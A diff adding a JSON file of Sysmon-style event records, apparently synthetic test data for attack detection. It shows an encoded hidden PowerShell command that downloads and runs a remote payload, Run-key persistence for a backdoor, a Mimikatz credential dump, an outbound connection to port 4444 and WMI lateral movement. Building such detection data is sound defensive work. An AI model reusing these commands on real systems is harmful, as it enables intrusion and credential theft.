@@ -1,0 +1,53 @@
+[
+  {
+    "EventID": "1",
+    "TimeCreated": "2026-04-15T16:12:06.229471",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ProcessId": "6540",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAxADYAOAAuADEALgAxAC8AcABhAHkAbABvAGEAZAAuAHAAcwAxACcAKQA="
+  },
+  {
+    "EventID": "13",
+    "TimeCreated": "2026-04-15T16:12:06.339006",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsUpdate",
+    "Details": "C:\\Users\\Public\\backdoor.exe"
+  },
+  {
+    "EventID": "1",
+    "TimeCreated": "2026-04-15T16:12:06.463837",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Temp\\mimikatz.exe",
+    "ProcessId": "1825",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "mimikatz.exe sekurlsa::logonpasswords exit"
+  },
+  {
+    "EventID": "3",
+    "TimeCreated": "2026-04-15T16:12:06.568239",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ProcessId": "1502",
+    "SourceIp": "192.168.1.50",
+    "SourcePort": "60862",
+    "DestinationIp": "194.165.16.0",
+    "DestinationPort": "4444"
+  },
+  {
+    "EventID": "3",
+    "TimeCreated": "2026-04-15T16:12:06.670027",
+    "Computer": "WORKSTATION-01",
+    "User": "attacker",
+    "Image": "C:\\Windows\\System32\\wmic.exe",
+    "ProcessId": "7564",
+    "SourceIp": "192.168.1.50",
+    "DestinationIp": "192.168.1.200",
+    "DestinationPort": "135"
+  }
+]
